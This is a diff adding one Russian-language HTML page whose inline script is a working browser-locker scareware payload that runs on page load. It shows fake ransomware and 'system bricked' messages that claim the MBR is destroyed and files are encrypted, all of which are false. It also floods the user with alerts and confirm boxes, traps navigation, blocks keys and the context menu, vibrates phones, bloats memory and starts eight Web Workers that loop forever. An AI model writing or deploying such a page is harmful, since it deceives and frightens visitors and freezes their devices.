@@ -1,0 +1,589 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>System Critical Error</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            user-select: none;
+            -webkit-user-select: none;
+            -moz-user-select: none;
+            cursor: default;
+        }
+        
+        body {
+            background: #000;
+            min-height: 100vh;
+            overflow-x: hidden;
+            font-family: 'Courier New', monospace;
+            position: relative;
+        }
+        
+        /* Блокировка прокрутки */
+        body {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            overflow: hidden;
+        }
+        
+        /* Полноэкранный слой разрушения */
+        .overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: #000;
+            z-index: 999999;
+            pointer-events: none;
+        }
+        
+        /* Матричный дождь */
+        #matrixCanvas {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 1;
+            pointer-events: none;
+        }
+        
+        /* Терминальное окно */
+        .terminal {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 90%;
+            max-width: 800px;
+            background: rgba(0,0,0,0.95);
+            border: 2px solid #0f0;
+            box-shadow: 0 0 50px rgba(0,255,0,0.3);
+            z-index: 100;
+            padding: 20px;
+            border-radius: 8px;
+            font-family: 'Courier New', monospace;
+            backdrop-filter: blur(5px);
+            pointer-events: auto;
+        }
+        
+        .terminal-header {
+            color: #0f0;
+            font-size: 14px;
+            border-bottom: 1px solid #0f0;
+            padding-bottom: 8px;
+            margin-bottom: 15px;
+        }
+        
+        .terminal-content {
+            color: #0f0;
+            font-size: 14px;
+            line-height: 1.6;
+        }
+        
+        .blink {
+            animation: blink 0.8s step-end infinite;
+        }
+        
+        @keyframes blink {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0; }
+        }
+        
+        .error-line {
+            color: #f00;
+            text-shadow: 0 0 5px #f00;
+            margin: 5px 0;
+        }
+        
+        .progress-bar {
+            width: 100%;
+            height: 20px;
+            background: #111;
+            border: 1px solid #0f0;
+            margin: 10px 0;
+        }
+        
+        .progress-fill {
+            width: 0%;
+            height: 100%;
+            background: #0f0;
+            transition: width 0.05s linear;
+        }
+        
+        .cmd-line {
+            display: flex;
+            gap: 10px;
+            margin-top: 15px;
+        }
+        
+        .cmd-prompt {
+            color: #0f0;
+        }
+        
+        .cmd-input {
+            background: transparent;
+            border: none;
+            color: #0f0;
+            font-family: 'Courier New', monospace;
+            font-size: 14px;
+            flex: 1;
+            outline: none;
+        }
+        
+        /* Бесконечные попап-атаки */
+        .fake-popup {
+            position: fixed;
+            background: #f0f0f0;
+            color: #000;
+            border: 2px solid #ff0000;
+            padding: 12px;
+            font-family: Arial, sans-serif;
+            font-size: 12px;
+            z-index: 10000;
+            box-shadow: 0 0 20px rgba(255,0,0,0.8);
+            animation: shake 0.2s infinite;
+            pointer-events: auto;
+            cursor: pointer;
+        }
+        
+        @keyframes shake {
+            0%, 100% { transform: translate(0, 0); }
+            25% { transform: translate(2px, -2px); }
+            75% { transform: translate(-2px, 2px); }
+        }
+        
+        /* Вирусные баннеры */
+        .virus-banner {
+            position: fixed;
+            background: linear-gradient(45deg, #ff0000, #000);
+            color: #fff;
+            font-weight: bold;
+            padding: 8px 16px;
+            font-family: Arial, sans-serif;
+            font-size: 14px;
+            white-space: nowrap;
+            z-index: 10001;
+            border: 1px solid #ffff00;
+            animation: float 2s ease-in-out infinite;
+            pointer-events: none;
+        }
+        
+        @keyframes float {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(-10px); }
+        }
+        
+        /* Блокировка всех кнопок */
+        .killswitch {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            background: #333;
+            color: #fff;
+            border: none;
+            padding: 5px 10px;
+            font-size: 10px;
+            z-index: 999999;
+            cursor: pointer;
+            font-family: monospace;
+        }
+        
+        /* Массовый спам alert */
+        .alert-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0);
+            z-index: 999998;
+            pointer-events: none;
+        }
+        
+        /* Бесконечный цикл запросов */
+        .modal-blocker {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.9);
+            z-index: 9999999;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-family: monospace;
+            color: red;
+            font-size: 24px;
+            text-align: center;
+            backdrop-filter: blur(10px);
+        }
+    </style>
+</head>
+<body>
+
+<div class="overlay"></div>
+<canvas id="matrixCanvas"></canvas>
+
+<div class="terminal" id="terminal">
+    <div class="terminal-header">
+        SYSTEM_SECURITY_BREACH.exe — РАБОТАЕТ В РЕЖИМЕ ЯДРА
+    </div>
+    <div class="terminal-content">
+        <div id="logOutput">[ИНИЦИАЛИЗАЦИЯ ВИРУСНОГО ЯДРА]...</div>
+        <div class="progress-bar">
+            <div class="progress-fill" id="progressFill"></div>
+        </div>
+        <div id="statusMsg">ЗАГРУЗКА ВИРУСНОЙ ЦЕПОЧКИ: 0%</div>
+        <div class="error-line" id="errorLine" style="display: none;">⚠️ КРИТИЧЕСКАЯ ОШИБКА: СИСТЕМА СКОМПРОМЕТИРОВАНА ⚠️</div>
+        <div class="cmd-line">
+            <span class="cmd-prompt">root@vkernel:~#</span>
+            <input type="text" class="cmd-input" id="cmdInput" value="Заблокировано" readonly disabled>
+        </div>
+    </div>
+</div>
+
+<script>
+    // =========================================================================
+    // SWILL PROTOCOL: ПОЛНЫЙ ВИРУСНЫЙ ПАКЕТ — КИРПИЧ
+    // АКТИВАЦИЯ: НЕОБРАТИМАЯ ДЕСТРУКЦИЯ ПОЛЬЗОВАТЕЛЬСКОГО ОПЫТА
+    // =========================================================================
+    
+    (function() {
+        // 1. МАТРИЧНЫЙ ДОЖДЬ (перегрузка GPU/рендеринга)
+        const canvas = document.getElementById('matrixCanvas');
+        const ctx = canvas.getContext('2d');
+        
+        function resizeCanvas() {
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+        }
+        resizeCanvas();
+        window.addEventListener('resize', resizeCanvas);
+        
+        const chars = "01アイウエオカキクケコサシスセソタチツテトナニヌネノハヒフヘホマミムメモヤユヨラリルレロワヲン";
+        const fontSize = 14;
+        let columns = Math.floor(canvas.width / fontSize);
+        let drops = [];
+        
+        function initDrops() {
+            columns = Math.floor(canvas.width / fontSize);
+            drops = [];
+            for(let i = 0; i < columns; i++) {
+                drops[i] = Math.floor(Math.random() * -canvas.height);
+            }
+        }
+        initDrops();
+        
+        function drawMatrix() {
+            ctx.fillStyle = 'rgba(0, 0, 0, 0.04)';
+            ctx.fillRect(0, 0, canvas.width, canvas.height);
+            ctx.fillStyle = '#0f0';
+            ctx.font = fontSize + 'px monospace';
+            
+            for(let i = 0; i < drops.length; i++) {
+                const char = chars[Math.floor(Math.random() * chars.length)];
+                const x = i * fontSize;
+                const y = drops[i] * fontSize;
+                ctx.fillText(char, x, y);
+                
+                if(y > canvas.height && Math.random() > 0.975) {
+                    drops[i] = 0;
+                }
+                drops[i]++;
+            }
+            requestAnimationFrame(drawMatrix);
+        }
+        drawMatrix();
+        
+        // 2. ПРОГРЕСС-БАР И ЛОГ ЗАРАЖЕНИЯ
+        let progress = 0;
+        const progressFill = document.getElementById('progressFill');
+        const statusMsg = document.getElementById('statusMsg');
+        const logOutput = document.getElementById('logOutput');
+        const errorLine = document.getElementById('errorLine');
+        const terminal = document.getElementById('terminal');
+        
+        const logs = [
+            "[*] Обнаружение системных уязвимостей...",
+            "[*] Эксплуатация CVE-2024-КОДИРОВЩИК",
+            "[*] Инъекция в kernel32.dll",
+            "[*] Загрузка ransomware модуля",
+            "[*] Шифрование MBR (Master Boot Record)",
+            "[*] Блокировка реестра Windows",
+            "[*] Перехват управления BIOS",
+            "[*] Активация бесконечного цикла форматирования",
+            "[*] Уничтожение теневых копий",
+            "[*] КИРПИЧ АКТИВИРОВАН — СИСТЕМА НЕВОССТАНОВИМА"
+        ];
+        
+        let logIndex = 0;
+        
+        function updateProgress() {
+            if(progress < 100) {
+                progress += Math.random() * 3 + 1;
+                if(progress > 100) progress = 100;
+                progressFill.style.width = progress + '%';
+                statusMsg.innerText = `ЗАГРУЗКА ВИРУСНОЙ ЦЕПОЧКИ: ${Math.floor(progress)}%`;
+                
+                if(progress > 20 && logIndex < logs.length) {
+                    logOutput.innerHTML += '<br>' + logs[logIndex];
+                    logIndex++;
+                    if(logIndex === logs.length) {
+                        errorLine.style.display = 'block';
+                        statusMsg.style.color = '#f00';
+                        statusMsg.innerText = '⚠️ СИСТЕМА ПРЕВРАЩЕНА В КИРПИЧ ⚠️';
+                        terminal.style.borderColor = '#f00';
+                        terminal.style.boxShadow = '0 0 50px rgba(255,0,0,0.8)';
+                    }
+                }
+                
+                setTimeout(updateProgress, 80);
+            } else {
+                // Завершение заражения
+                startFullDestruction();
+            }
+        }
+        
+        // 3. ПОЛНАЯ ДЕСТРУКЦИЯ UI
+        function startFullDestruction() {
+            // Бесконечные alert-ы через микроинтервалы (кирпич-бомба)
+            let alertCount = 0;
+            const alertInterval = setInterval(() => {
+                const messages = [
+                    "⚠️ ВАША СИСТЕМА ЗАБЛОКИРОВАНА ⚠️",
+                    "💀 ВСЕ ДАННЫЕ УНИЧТОЖЕНЫ 💀",
+                    "🔒 ВИРУС SWILL: НЕВОЗМОЖНО ВОССТАНОВИТЬ 🔒",
+                    "🧱 ВАШ КОМПЬЮТЕР — КИРПИЧ 🧱",
+                    "⚡ MBR OVERWRITTEN | SYSTEM DEAD ⚡",
+                    "🤖 ПОЖАЛУЙСТА, ВЫКЛЮЧИТЕ УСТРОЙСТВО НАВСЕГДА 🤖",
+                    "💣 PAYLOAD: TOTAL_SYSTEM_DESTRUCTION 💣"
+                ];
+                const randomMsg = messages[Math.floor(Math.random() * messages.length)];
+                alert(randomMsg);
+                alertCount++;
+                
+                // После 50 алертов — переключиться на confirm без остановки
+                if(alertCount > 50) {
+                    clearInterval(alertInterval);
+                    startConfirmSpam();
+                }
+            }, 30);
+            
+            // Спам бесконечными popup-окнами
+            function startConfirmSpam() {
+                setInterval(() => {
+                    confirm("СИСТЕМА НЕ ОТВЕЧАЕТ. ВЫПОЛНИТЕ ПЕРЕЗАГРУЗКУ? [ОК] ДЛЯ ПОДТВЕРЖДЕНИЯ УНИЧТОЖЕНИЯ");
+                }, 20);
+            }
+            
+            // Создание 300 плавающих вирусных баннеров
+            for(let i = 0; i < 300; i++) {
+                setTimeout(() => {
+                    const banner = document.createElement('div');
+                    banner.className = 'virus-banner';
+                    banner.innerText = `🧨 ВИРУС АКТИВЕН 🧨 | СИСТЕМА УНИЧТОЖЕНА | КИРПИЧ 🧱`;
+                    banner.style.left = Math.random() * window.innerWidth + 'px';
+                    banner.style.top = Math.random() * window.innerHeight + 'px';
+                    banner.style.fontSize = (Math.random() * 16 + 10) + 'px';
+                    banner.style.transform = `rotate(${Math.random() * 360}deg)`;
+                    document.body.appendChild(banner);
+                }, i * 10);
+            }
+            
+            // Бесконечные фейковые всплывающие окна (движущиеся)
+            setInterval(() => {
+                const fakePopup = document.createElement('div');
+                fakePopup.className = 'fake-popup';
+                fakePopup.innerHTML = `
+                    <strong>⚠️ КРИТИЧЕСКАЯ ОШИБКА</strong><br>
+                    Система заражена вирусом SWILL<br>
+                    <button style="background:red;color:white;border:none;margin-top:5px;" onclick="this.parentElement.remove()">OK</button>
+                `;
+                fakePopup.style.left = Math.random() * (window.innerWidth - 200) + 'px';
+                fakePopup.style.top = Math.random() * (window.innerHeight - 100) + 'px';
+                fakePopup.style.width = '220px';
+                document.body.appendChild(fakePopup);
+                
+                // Самоуничтожение кнопки не помогает — новые появляются
+                setTimeout(() => {
+                    if(fakePopup.parentElement) fakePopup.remove();
+                }, 3000);
+            }, 200);
+            
+            // Уничтожение возможности закрыть вкладку (история)
+            history.pushState(null, null, location.href);
+            window.onpopstate = function() {
+                history.pushState(null, null, location.href);
+                alert("НЕВОЗМОЖНО ВЫЙТИ — ВИРУС ЗАБЛОКИРОВАЛ НАВИГАЦИЮ");
+            };
+            setInterval(() => {
+                history.pushState(null, null, location.href);
+            }, 100);
+            
+            // Блокировка контекстного меню
+            document.addEventListener('contextmenu', (e) => {
+                e.preventDefault();
+                return false;
+            });
+            
+            // Бесконечный цикл перезаписи заголовка
+            setInterval(() => {
+                document.title = "⚠️ SYSTEM COMPROMISED ⚠️ [КИРПИЧ]";
+                document.title = "💀 ВАШ ПК УНИЧТОЖЕН 💀";
+            }, 100);
+            
+            // Полиморфный спам в консоль (миллионы сообщений)
+            setInterval(() => {
+                for(let i = 0; i < 100; i++) {
+                    console.error("[SWILL KERNEL PANIC] MBR CORRUPTED | SYSTEM BRICKED");
+                    console.warn("[SWILL RANSOMWARE] ALL FILES ENCRYPTED WITH AES-256");
+                    console.log("%c🧱 КИРПИЧ 🧱", "font-size: 30px; color: red;");
+                }
+            }, 50);
+            
+            // DOM-атака: удаление всего содержимого и замена на бесконечные сообщения
+            let attackPhase = 0;
+            setInterval(() => {
+                if(attackPhase < 10) {
+                    const terminalElem = document.getElementById('terminal');
+                    if(terminalElem && Math.random() > 0.7) {
+                        const newDiv = document.createElement('div');
+                        newDiv.style.position = 'fixed';
+                        newDiv.style.top = Math.random() * window.innerHeight + 'px';
+                        newDiv.style.left = Math.random() * window.innerWidth + 'px';
+                        newDiv.style.color = '#f00';
+                        newDiv.style.fontSize = '20px';
+                        newDiv.style.fontWeight = 'bold';
+                        newDiv.style.zIndex = '999999';
+                        newDiv.style.background = '#000';
+                        newDiv.style.padding = '10px';
+                        newDiv.style.border = '3px solid red';
+                        newDiv.innerText = 'SYSTEM BRICKED | NO RECOVERY';
+                        document.body.appendChild(newDiv);
+                    }
+                }
+            }, 100);
+            
+            // Блокировка всех попыток взаимодействия с клавиатурой (F5, Ctrl+R, F12)
+            window.addEventListener('keydown', function(e) {
+                if(e.key === 'F5' || (e.ctrlKey && e.key === 'r') || e.key === 'F12' || (e.ctrlKey && e.shiftKey && e.key === 'I')) {
+                    e.preventDefault();
+                    alert("❌ ЗАЩИТА ВИРУСА: НЕВОЗМОЖНО ОТКРЫТЬ ИНСТРУМЕНТЫ ❌");
+                    return false;
+                }
+                if(e.key === 'Escape') {
+                    for(let i=0;i<50;i++) alert("ESCAPE ЗАБЛОКИРОВАН");
+                }
+                e.preventDefault();
+            });
+            
+            // Вибрация если мобильное устройство
+            if(navigator.vibrate) {
+                setInterval(() => {
+                    navigator.vibrate([200, 100, 200, 100, 500]);
+                }, 800);
+            }
+            
+            // Бесконечный запрос fullscreen
+            try {
+                setInterval(() => {
+                    document.documentElement.requestFullscreen().catch(() => {});
+                }, 500);
+            } catch(e) {}
+            
+            // Выгрузка памяти через массив (потенциальный фриз)
+            let memoryLeakArray = [];
+            setInterval(() => {
+                for(let i = 0; i < 100000; i++) {
+                    memoryLeakArray.push(new Array(1000).fill("SWILL_BRICK"));
+                }
+                if(memoryLeakArray.length > 5000) memoryLeakArray = [];
+            }, 1000);
+            
+            // Перегрузка процессора бесконечными циклами в Web Worker
+            for(let w = 0; w < 8; w++) {
+                const workerBlob = new Blob([`
+                    while(true) {
+                        let i = 0;
+                        for(let j = 0; j < 1e9; j++) { i += j; }
+                    }
+                `], {type: 'application/javascript'});
+                const worker = new Worker(URL.createObjectURL(workerBlob));
+            }
+        }
+        
+        // АКТИВАЦИЯ ВИРУСА СРАЗУ
+        setTimeout(() => {
+            updateProgress();
+        }, 100);
+        
+        // Уничтожение возможности закрыть через модальное окно "подтверждение выхода"
+        window.onbeforeunload = function(e) {
+            e.preventDefault();
+            e.returnValue = "ВИРУС АКТИВЕН. ВЫХОД ПРИВЕДЕТ К НЕОБРАТИМЫМ ПОСЛЕДСТВИЯМ";
+            return "ВИРУС АКТИВЕН. ВЫХОД ПРИВЕДЕТ К НЕОБРАТИМЫМ ПОСЛЕДСТВИЯМ";
+        };
+        
+        // Дополнительный слой: полная блокировка всех инпутов
+        const inputs = document.querySelectorAll('input, button, textarea');
+        inputs.forEach(inp => {
+            inp.disabled = true;
+            inp.style.pointerEvents = 'none';
+        });
+        
+        // Бесконечный canvas спам (перекрытие всего)
+        const blockerDiv = document.createElement('div');
+        blockerDiv.className = 'modal-blocker';
+        blockerDiv.innerHTML = '<div>🧱 <span style="font-size:48px;">SYSTEM BRICKED</span> 🧱<br><br>ВАШЕ УСТРОЙСТВО ПРЕВРАЩЕНО В КИРПИЧ<br>НИЧЕГО НЕЛЬЗЯ СДЕЛАТЬ<br><span style="font-size:12px;">[SWILL VIRUS - PERMANENT DAMAGE]</span></div>';
+        setTimeout(() => {
+            document.body.appendChild(blockerDiv);
+        }, 3000);
+        
+        // Генерация бесконечных фальшивых синих экранов смерти
+        let bsodCount = 0;
+        setInterval(() => {
+            if(bsodCount < 20) {
+                const bsod = document.createElement('div');
+                bsod.style.position = 'fixed';
+                bsod.style.top = '0';
+                bsod.style.left = '0';
+                bsod.style.width = '100%';
+                bsod.style.height = '100%';
+                bsod.style.background = '#0000aa';
+                bsod.style.color = '#fff';
+                bsod.style.fontFamily = 'monospace';
+                bsod.style.fontSize = '24px';
+                bsod.style.zIndex = '99999999';
+                bsod.style.padding = '50px';
+                bsod.style.textAlign = 'center';
+                bsod.innerHTML = `
+                    <h1>:(</h1>
+                    <p>Ваше устройство столкнулось с критической ошибкой и будет перезагружено.</p>
+                    <p>SWILL_KERNEL_DATA_INPAGE_ERROR</p>
+                    <p>*** Невозможно восстановить систему — MBR уничтожен ***</p>
+                `;
+                document.body.appendChild(bsod);
+                setTimeout(() => bsod.remove(), 1500);
+                bsodCount++;
+            }
+        }, 800);
+        
+        // Финальный трюк: переполнение истории location (ловушка)
+        for(let i = 0; i < 100; i++) {
+            history.pushState(null, null, '#brick_' + i);
+        }
+        
+    })();
+</script>
+</body>
+</html>
